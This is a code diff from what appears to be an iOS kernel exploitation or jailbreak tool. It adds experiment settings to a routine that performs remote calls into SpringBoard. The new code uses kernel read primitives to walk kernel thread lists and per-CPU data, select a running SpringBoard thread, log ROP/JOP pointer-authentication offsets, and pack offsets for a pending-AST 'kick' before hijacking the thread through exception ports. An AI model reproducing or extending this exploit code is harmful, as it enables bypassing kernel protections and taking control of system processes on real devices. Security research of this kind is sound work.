@@ -90,6 +90,37 @@ uint32_t TerminusResolvedTaskSharedSlideOffset;
 
 static BOOL gRCDuoCleanupRequiresReboot;
 
+static pthread_mutex_t gRCDuoExperimentMutex = PTHREAD_MUTEX_INITIALIZER;
+static KRWDuoExperimentConfig gRCDuoExperimentConfig = {0};
+
+void krw_duo_experiment_config_reset(void) {
+    pthread_mutex_lock(&gRCDuoExperimentMutex);
+    gRCDuoExperimentConfig = (KRWDuoExperimentConfig){0};
+    pthread_mutex_unlock(&gRCDuoExperimentMutex);
+}
+
+void krw_duo_experiment_config_get(KRWDuoExperimentConfig *out) {
+    if (!out) return;
+    pthread_mutex_lock(&gRCDuoExperimentMutex);
+    *out = gRCDuoExperimentConfig;
+    pthread_mutex_unlock(&gRCDuoExperimentMutex);
+}
+
+void krw_duo_experiment_config_set(const KRWDuoExperimentConfig *config) {
+    if (!config) return;
+    pthread_mutex_lock(&gRCDuoExperimentMutex);
+    gRCDuoExperimentConfig = *config;
+    gRCDuoExperimentConfig.reserved = 0;
+    pthread_mutex_unlock(&gRCDuoExperimentMutex);
+}
+
+int KRWDuoExperimentA15MachineKeysActive(void) {
+    pthread_mutex_lock(&gRCDuoExperimentMutex);
+    int active = gRCDuoExperimentConfig.machineKeysA15 != 0;
+    pthread_mutex_unlock(&gRCDuoExperimentMutex);
+    return active;
+}
+
 BOOL TerminusDuoCleanupRequiresReboot(void) {
     return gRCDuoCleanupRequiresReboot;
 }
@@ -10659,6 +10690,13 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
     }
 
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    KRWDuoExperimentConfig experimentConfig = {0};
+    krw_duo_experiment_config_get(&experimentConfig);
+    RCLog(logger,
+          @"RC DUO CONFIG threadSelect=%d machineKeysA15=%d propagateCpuPendingAST=%d rop=0x%x jop=0x%x",
+          experimentConfig.threadSelect, experimentConfig.machineKeysA15,
+          experimentConfig.propagateCpuPendingAST, o->thread_rop_pid,
+          o->thread_jop_pid);
     NSError *operationError = nil;
     mach_port_t selfThreadMach = MACH_PORT_NULL;
     mach_port_t dummyThreadMach = MACH_PORT_NULL;
@@ -10744,7 +10782,11 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
                        &operationError, @"SpringBoard first thread")) {
         goto cleanup;
     }
-    if (targetNonMain) {
+    int threadSelect = experimentConfig.threadSelect;
+    if (threadSelect == 0) threadSelect = targetNonMain ? 2 : 1;
+    if (threadSelect == 1) {
+        /* Main thread: already loaded above. */
+    } else if (threadSelect == 2) {
         uint64_t firstThread = targetThread;
         uint64_t secondThread = 0;
         if (!RCReadPointer(firstThread + o->thread_task_threads, &secondThread,
@@ -10759,6 +10801,62 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
          * thread pointer for non-first threads (the first thread's prev is
          * the task's thread-list head address). */
         targetExpectedPrev = firstThread;
+    } else if (threadSelect == 3) {
+        /* Bounded active-thread scan: pick the SpringBoard thread currently
+         * published in its cpu_data.cpu_active_thread. */
+        uint64_t scanThread = targetThread;
+        uint64_t scanPrev = targetListHead;
+        uint64_t chosen = 0, chosenPrev = 0;
+        unsigned scanned = 0;
+        for (unsigned i = 0; i < 16 && scanThread; ++i) {
+            uint64_t cpuDataRaw = 0;
+            if (!RCRead64(scanThread + o->thread_machine_cpu_data,
+                          &cpuDataRaw, &operationError,
+                          @"scan thread cpu_data")) goto cleanup;
+            uint64_t cpuData = RCPointerForAccess(cpuDataRaw);
+            unsigned active = 0;
+            if (RCIsKernelPointer(cpuData)) {
+                uint64_t activeRaw = 0;
+                if (!RCRead64(cpuData + o->cpu_active_thread, &activeRaw,
+                              &operationError, @"scan cpu active_thread")) {
+                    goto cleanup;
+                }
+                uint64_t activeThread = RCPointerForAccess(activeRaw);
+                if (RCIsKernelPointer(activeThread) &&
+                    RCCanonicalize(activeThread) ==
+                        RCCanonicalize(scanThread)) {
+                    active = 1;
+                }
+            }
+            scanned++;
+            if (active) {
+                chosen = scanThread;
+                chosenPrev = scanPrev;
+                break;
+            }
+            uint64_t nextThread = 0;
+            if (!RCReadPointer(scanThread + o->thread_task_threads,
+                               &nextThread, &operationError,
+                               @"scan next thread")) goto cleanup;
+            if (RCCanonicalize(nextThread) == RCCanonicalize(targetListHead))
+                break;
+            scanPrev = scanThread;
+            scanThread = nextThread;
+        }
+        RCLog(logger,
+              @"RC DUO SCAN threads=%u selected=0x%016llx prev=0x%016llx",
+              scanned, chosen, chosenPrev);
+        if (!chosen) {
+            operationError = RCError(47,
+                @"SpringBoard active-thread scan found no running thread");
+            goto cleanup;
+        }
+        targetThread = chosen;
+        targetExpectedPrev = chosenPrev;
+    } else {
+        operationError = RCError(48, [NSString stringWithFormat:
+            @"unknown Duo threadSelect %d", experimentConfig.threadSelect]);
+        goto cleanup;
     }
     if (!RCReadPointer(targetThread + o->thread_t_tro, &targetTro,
                        &operationError, @"SpringBoard thread_ro") ||
@@ -11043,6 +11141,19 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
         .restoreAddress = { machInfoAddress, codeAddress },
         .restoreValue = { originalMachInfo, originalCode },
     };
+    if (experimentConfig.propagateCpuPendingAST) {
+        postWake.kickThread = targetThread;
+        postWake.kickPacked =
+            ((uint64_t)(o->thread_machine_cpu_data & 0xffff)) |
+            ((uint64_t)(o->cpu_active_thread & 0xffff) << 16) |
+            ((uint64_t)(o->cpu_pending_ast & 0xffff) << 32) |
+            ((uint64_t)(RCASTGuard & 0xffff) << 48);
+        RCLog(logger,
+              @"RC DUO KICK thread=0x%016llx cpuDataOff=0x%x activeOff=0x%x pendingOff=0x%x guard=0x%llx packed=0x%016llx",
+              targetThread, o->thread_machine_cpu_data,
+              o->cpu_active_thread, o->cpu_pending_ast,
+              (unsigned long long)RCASTGuard, postWake.kickPacked);
+    }
     if (!RCSetExceptionPortWithTRODance(
             selfTask, targetTask, targetThread,
             targetTro,
